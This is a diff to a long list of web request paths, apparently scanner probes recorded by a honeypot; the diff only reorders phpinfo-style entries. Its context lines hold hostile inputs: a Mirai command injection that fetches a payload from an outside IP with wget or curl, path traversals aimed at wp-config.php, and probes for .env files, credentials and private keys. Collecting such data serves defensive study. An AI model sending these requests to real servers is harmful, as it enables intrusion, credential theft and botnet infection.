@@ -12,9 +12,9 @@ app/.env
 .env.save
 api/.env
 .aws/credentials
-.env.dev
 .env.old
 config/.env
+.env.dev
 .env.prod
 phpinfo.php
 config.json
@@ -26,17 +26,17 @@ backend/.env
 laravel/.env
 docker-compose.yml
 .env.development
-.gitlab-ci.yml
 info.php
+.gitlab-ci.yml
 .git/HEAD
 mcp
 public/.env
 src/.env
 web/.env
 frontend/.env
+_profiler/phpinfo
 wp-config.php
 .well-known/security.txt
-_profiler/phpinfo
 server/.env
 admin/.env
 mcp/
@@ -48,8 +48,8 @@ site/.env
 www/.env
 core/.env
 .env.testing
-developmentserver/metadatauploader
 test.php
+developmentserver/metadatauploader
 api/mcp
 docker-compose.yaml
 prod/.env
@@ -182,6 +182,7 @@ services/.env
 bak/.env
 beta/.env
 download/.env
+phpinfo
 requirements.txt
 saas/.env
 temp/.env
@@ -193,7 +194,6 @@ credentials.xml
 crossdomain.xml
 images/.env
 login/.env
-phpinfo
 static/.env
 tmp/.env
 .env.save.1
@@ -521,6 +521,9 @@ config.yml
 config/environment.rb
 dist/.env
 django/settings.py
+i.php
+php.php
+php_info.php
 portal/redlion
 protected/.env
 raw
@@ -548,13 +551,10 @@ env.txt
 ews/exchange.asmx
 frontend/.env.local
 hudson
-i.php
 livewire/update
 logon/LogonPoint/index.html
 manager/text/list
 myapp/settings.py
-php.php
-php_info.php
 v1/models
 wp-admin/.env
 wp-config.txt
@@ -767,6 +767,7 @@ mifs/user/login.jsp
 modules/faxnew/lang/
 php/login.php
 php/ztp_gate.php/.js.map
+pi.php
 portal/webclient/index.html
 psnlink/.env
 remote
@@ -795,6 +796,7 @@ RDWeb/Pages/en-US/login.aspx
 __tests__/test-become/.env
 actuator
 admin.php
+admin/info.php
 api-docs
 api/.env.staging
 api/config
@@ -836,7 +838,7 @@ new/.env.production
 next.config.js
 parameters.yml
 password/reset
-pi.php
+phpversion.php
 private.key
 proc/self/environ
 public/.env.local
@@ -865,8 +867,8 @@ wp-json/
 admin/.env.local
 admin/.env.staging
 admin/assets/js/views/login.js
-admin/info.php
 admin/login/livewire/update
+admin/phpinfo.php
 api/.env.example
 api/config.json
 api/health
@@ -911,7 +913,7 @@ master/.env
 mcp.json
 node_modules/.env
 onboarding
-phpversion.php
+pinfo.php
 pom.xml
 product/.env.staging
 react/.env
@@ -953,7 +955,6 @@ __ENV.js
 _netrc
 _profiler/phpinfo.php
 access.log
-admin/phpinfo.php
 ai/site-profile.json
 angular/config.json
 api/client/update?arch=amd64&commit=08059e95dacafe0bf6e5782f8e2c8ec9cd8c5a17&os=windows
@@ -971,6 +972,7 @@ app/.env.dist
 app/.env.sample
 app/.env.save
 app/.env.staging
+app/phpinfo.php
 appsettings.Development.json
 auth/config.json
 authorized_keys
@@ -1037,7 +1039,6 @@ p.php
 packages/.env
 php-info.php
 phpmyadmin/config.inc.php
-pinfo.php
 portal/
 private.pem
 public/.env.bak
@@ -1164,6 +1165,7 @@ api/.env.dist
 api/.env.save
 api/active-coins
 api/docs
+api/phpinfo.php
 api/v1.0/environment
 api/v1/check-version
 api/v1/pods
@@ -1178,7 +1180,6 @@ app/amplify.yaml
 app/amplify.yml
 app/code/community/Nosto/Tagging/.env
 app/frontend/.env
-app/phpinfo.php
 app/terraform.tfstate
 app1-static/.env
 app2-static/.env
@@ -1227,6 +1228,7 @@ cf_scripts/scripts/ajax/ckeditor/ckeditor.js
 cgi-bin/info.cgi
 cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff)
 cgi-bin/param.cgi?get_device_conf
+cgi-bin/phpinfo.php
 cgi-mod/header_logo.cgi?size=big
 ch6-mytodo/.env
 ch8b-mytodo/.env
@@ -1254,6 +1256,7 @@ dashboard/
 dashboard/favicon.ico
 db/.env
 db_backup.sql
+debug/phpinfo.php
 demo/.env.local
 demo/.env.production
 demo/.env.staging
@@ -1413,6 +1416,7 @@ sample.env
 samples/docker/deploymentscripts/.env
 scripts/fvt/.env
 serve-browserbench/.env
+server.php
 server/.env.staging
 server/config/.env
 service/.env.local
@@ -1621,7 +1625,6 @@ api/actuator/env
 api/graphql
 api/hyper.Index/config
 api/login
-api/phpinfo.php
 api/route
 api/shared/.env
 api/shared/config.env
@@ -1669,6 +1672,7 @@ babel-plugin-dotenv/test/fixtures/prod-env/.env
 backend/.aws/credentials
 backend/.env.example
 backend/config/.env
+backend/phpinfo.php
 bedrock.config
 bedrock.json
 bedrock.yml
@@ -1682,7 +1686,6 @@ boxes/oracle-vagrant-boxes/OLCNE/.env
 buildspec.yml
 cardea/backend/.env
 cdn/.env
-cgi-bin/phpinfo.php
 ch2-mytodo/.env
 ch8-mytodo/.env
 ch8a-mytodo/.env
@@ -1759,7 +1762,6 @@ db/websql/index.php?lang=en
 dbadmin/index.php?lang=en
 debug/default/view
 debug/default/view.html
-debug/phpinfo.php
 default.asp
 default/.env
 delivery/.env
@@ -1887,6 +1889,7 @@ nmaplowercheck1792956439
 nmaplowercheck1792956465
 node/.env_example
 old/
+old/phpinfo.php
 onvif/device_service
 op/1_md/1/1/1/1/9
 openai.config
@@ -1993,7 +1996,6 @@ secrets.js
 secrets.toml
 secure/.env
 server.crt
-server.php
 serviceAccountCredentials.json
 services/deployment-agent/.env
 services/minio/.env
@@ -3032,7 +3034,6 @@ backend/admin/.env
 backend/app/.env
 backend/config.env
 backend/config.json
-backend/phpinfo.php
 backendfinaltest/.env
 backup.7z
 backup.sh
@@ -3154,6 +3155,7 @@ ch7-mytodo/.env
 ch7a-mytodo/.env
 challenges/.env
 chat-client/.env
+check.php
 ci-cd/.env
 ci/phpci.yml
 ckeditor/.travis.yml
@@ -3954,7 +3956,6 @@ old/.env.bak
 old/.env.dev
 old/.env.dist
 old/config.env
-old/phpinfo.php
 old_phpinfo.php
 oldsanta/.env
 opcache-status/opcache.php
@@ -4013,9 +4014,11 @@ php.php5
 php.php7
 php/ViewUserInfo.php
 php/info%252ephp
+php/info.php
 php/model/sql.php
 php2.php
 php8.php
+php_version.php
 phpci.yml
 phpcs.xml
 phpi.php
@@ -4023,6 +4026,7 @@ phpinfo.old
 phpinfo1.php
 phpinfo2.php
 phpmyadmin.php
+phpmyadmin/phpinfo.php
 phpspec.yml
 phpstan.neon
 phpunit.xml
@@ -4242,6 +4246,7 @@ sendgrid/.env.jpg
 sendgrid_email/.env
 sendgrid_email/.env.jpg
 sendinblue.env
+server-info.php
 server-info.php?v=HaLmL
 server.ini
 server/.env.bak
@@ -4645,6 +4650,7 @@ workers/.env
 wp-admin/admin-ajax.php?action=download_file&path=../../../wp-config.php
 wp-admin/admin-ajax.php?action=duplicator_download&file=../wp-config.php
 wp-admin/admin-ajax.php?action=revslider_show_image&img=../wp-config.php
+wp-admin/phpinfo.php
 wp-app.log
 wp-cli.yml
 wp-config.save
@@ -5685,7 +5691,6 @@ challenge?nonce=926f4ab286ff7a9835f624936948a7dc
 chart/values.yaml
 charts/values.yaml?v=18e6211fa9d09365
 chatbot/.env?v=18e6211f1825c386
-check.php
 ci.zip
 ci/%252eenv
 ci/.env?v=z0emT
@@ -6472,18 +6477,15 @@ photo/webapi/query.php?api=SYNO.API.Info&method=query&version=1
 php%252ephp
 php-info.php?v=GZHRZ
 php.php?v=BddwN
-php/info.php
 php/info.php?v=nJSUj
 php/phpinfo.php
 phpMyAdmin/index.php?v=18e6211c814f31f9
-php_version.php
 phpinf.php
 phpinfo.php.txt
 phpinfo.php3
 phpinfo.php?v=18e62112141da66e
 phpinfo?v=18e621121066ad98
 phpmyadmin/
-phpmyadmin/phpinfo.php
 phpmyadmin?v=18e6211cfb5288ed
 pipeline.zip
 platform/%2eenv?v=xgirq
@@ -6639,7 +6641,6 @@ sendgrid.json
 server-info
 server-info%252ephp
 server-info%2ephp?v=cWlUS
-server-info.php
 server-info.php?v=18e62111ef76c3cb
 server-info?v=18e62111e786be0d
 server-status?v=18e62110fe791d74
@@ -6997,7 +6998,6 @@ wp-admin/admin-ajax.php?action=wmuUploadFiles
 wp-admin/admin-ajax.php?action=wpgdprc_process_action
 wp-admin/admin-ajax.php?action=wpr_addons_upload_file
 wp-admin/admin-ajax.php?template=../../../../../../../wp-config&value=a&min_symbols=1
-wp-admin/phpinfo.php
 wp-config-sample.php
 wp-config.bak?v=18e6211304a989f8
 wp-config.orig
